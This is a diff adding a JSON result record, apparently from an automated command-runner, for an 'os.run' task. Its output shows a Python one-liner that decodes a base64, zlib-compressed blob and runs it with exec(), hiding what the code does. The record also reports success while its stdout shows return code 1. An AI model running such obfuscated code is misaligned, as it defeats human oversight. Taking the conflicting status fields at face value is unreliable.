@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261205-pha-050",
+  "replyTo": "task-20261205-pha-050",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-10T10:27:17.907964+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJyVUN9PwjAQft9fcdnLIFmXqUgChAczkWBACOATI2ZsVWu6trneoib+8d404BuJL+1d7/tx/VTtLBL45uDQltL7IFvcwhh2obPvEv2r1DqMQ/FgV2iflZZtk9m6LkzF5VSSWP0SQcwqGFz1QUwQLd6UpKyBDVMM6c/MGlKmkfAFG6llSWJ5eOMLZlWcrR7jDRVIW1W3gDuLdUFirjyNIBJCzJdTPqMRtHatEktClA3z/J41vVjIShV57h13rpcO0kTblwjEtlAaeun5jX4tJuv1/10k4tHl4vq8S7gPkGP9yznBxnQ46xjKwlGD8sk25Boab7GRMZD8OJWcCs/G/bQbOFSGOuE6C2PABCUTTWkreZxg4qli8AnJ//qB8jNvuxOXaTrcd4Nvf3enug==')).decode())\nRC 1\n---LOG---\n---ERRLOG---\n\nERR \n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261210-135717.log",
+    "duration_ms": 1948,
+    "success": true
+  }
+}
